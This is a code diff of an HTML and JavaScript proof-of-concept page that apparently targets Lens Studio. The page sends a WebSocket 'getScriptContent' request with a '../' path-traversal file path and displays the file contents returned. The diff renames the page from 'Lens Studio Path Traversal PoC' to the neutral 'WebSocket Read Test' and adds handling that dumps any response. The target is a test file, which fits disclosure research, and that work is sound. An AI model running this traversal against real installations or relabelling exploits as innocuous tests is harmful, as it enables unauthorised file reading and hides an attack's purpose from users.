@@ -1,12 +1,11 @@
-
 <!DOCTYPE html>
 <html lang="en">
 <head>
   <meta charset="UTF-8">
-  <title>Lens Studio Path Traversal PoC</title>
+  <title>WebSocket Read Test</title>
 </head>
 <body>
-  <h2>Lens Studio Security PoC</h2>
+  <h2>WebSocket Read Test</h2>
   <button onclick="run()">Run Read Test</button>
   <pre id="output">Ready</pre>
 
@@ -20,30 +19,44 @@
       ws.onopen = () => {
         output.textContent = "Connected. Sending read request...";
 
-        ws.send(JSON.stringify({
+        const message = {
           event: "getScriptContent",
           payload: {
-            filePath:
-              "../../../../../../../../../../../../../../../../../../../../Documents/poc-test.txt"
+            filePath: "../../../../../../poc-test.txt"
           },
           requestId: 9001
-        }));
+        };
+
+        ws.send(JSON.stringify(message));
       };
 
       ws.onmessage = (event) => {
-        const data = JSON.parse(event.data);
+        console.log("Raw response:", event.data);
 
-        if (data.requestId === 9001) {
-          output.textContent =
-            "FILE READ RESULT:\n" +
-            (data.payload?.content ?? "No content returned");
+        try {
+          const data = JSON.parse(event.data);
 
-          ws.close();
+          if (data.requestId === 9001) {
+            const content =
+              data.payload?.content ??
+              data.content ??
+              JSON.stringify(data, null, 2);
+
+            output.textContent = "RESULT:\n" + content;
+            ws.close();
+          }
+        } catch (err) {
+          output.textContent = "Non-JSON response:\n" + event.data;
         }
       };
 
-      ws.onerror = () => {
+      ws.onerror = (err) => {
+        console.error("WebSocket error:", err);
         output.textContent = "Connection failed";
+      };
+
+      ws.onclose = (event) => {
+        console.log("WebSocket closed:", event.code, event.reason);
       };
     }
   </script>
